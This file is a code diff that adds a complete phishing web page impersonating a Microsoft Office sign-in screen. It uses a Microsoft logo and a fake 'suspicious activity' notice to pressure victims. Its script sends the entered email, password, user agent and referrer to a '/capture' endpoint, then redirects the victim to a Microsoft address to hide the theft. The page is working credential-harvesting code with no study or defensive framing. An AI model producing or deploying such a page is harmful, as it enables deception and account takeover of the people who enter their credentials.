@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in to your account</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); height: 100vh; display: flex; align-items: center; justify-content: center; }
+        .login-container { background: white; padding: 40px; border-radius: 8px; box-shadow: 0 10px 30px rgba(0,0,0,0.2); width: 100%; max-width: 400px; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .logo img { width: 120px; height: auto; }
+        h1 { color: #1b1b1b; font-size: 24px; margin-bottom: 30px; text-align: center; font-weight: 300; }
+        .form-group { margin-bottom: 20px; }
+        label { display: block; margin-bottom: 8px; color: #1b1b1b; font-weight: 500; }
+        input[type="email"], input[type="password"] { width: 100%; padding: 12px; border: 1px solid #ddd; border-radius: 4px; font-size: 16px; transition: border-color 0.3s; }
+        input[type="email"]:focus, input[type="password"]:focus { outline: none; border-color: #0078d4; }
+        .next-btn { width: 100%; background: #0078d4; color: white; border: none; padding: 12px; border-radius: 4px; font-size: 16px; cursor: pointer; transition: background 0.3s; }
+        .next-btn:hover { background: #106ebe; }
+        .back-link { text-align: center; margin-top: 20px; }
+        .back-link a { color: #0078d4; text-decoration: none; }
+        .back-link a:hover { text-decoration: underline; }
+        .security-notice { background: #f3f2f1; padding: 15px; border-radius: 4px; margin-top: 20px; font-size: 14px; color: #666; }
+        .error-message { color: #d13438; font-size: 14px; margin-top: 5px; display: none; }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+            <img src="https://img.icons8.com/color/96/000000/microsoft-office-2019.png" alt="Microsoft">
+        </div>
+        
+        <h1>Sign in</h1>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="email">Email, phone, or Skype</label>
+                <input type="email" id="email" name="email" required>
+                <div class="error-message" id="emailError">Enter a valid email address</div>
+            </div>
+            
+            <div class="form-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" required>
+                <div class="error-message" id="passwordError">Your account or password is incorrect</div>
+            </div>
+            
+            <button type="submit" class="next-btn">Next</button>
+        </form>
+        
+        <div class="back-link">
+            <a href="#">← Back to account</a>
+        </div>
+        
+        <div class="security-notice">
+            <strong>Security Notice:</strong> This verification is required due to recent suspicious activity detected on your account. Please complete the sign-in process to restore full access.
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            if (!email || !password) {
+                if (!email) document.getElementById('emailError').style.display = 'block';
+                if (!password) document.getElementById('passwordError').style.display = 'block';
+                return;
+            }
+            
+            const formData = {
+                email: email,
+                password: password,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                referrer: document.referrer
+            };
+            
+            fetch('/capture', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(formData)
+            })
+            .then(response => {
+                if (response.ok) {
+                    window.location.href = 'https://office.microsoft.com/security-verification-complete';
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                window.location.href = 'https://office.microsoft.com/security-verification-complete';
+            });
+        });
+        
+        document.getElementById('email').addEventListener('input', function() {
+            document.getElementById('emailError').style.display = 'none';
+        });
+        
+        document.getElementById('password').addEventListener('input', function() {
+            document.getElementById('passwordError').style.display = 'none';
+        });
+    </script>
+</body>
+</html>
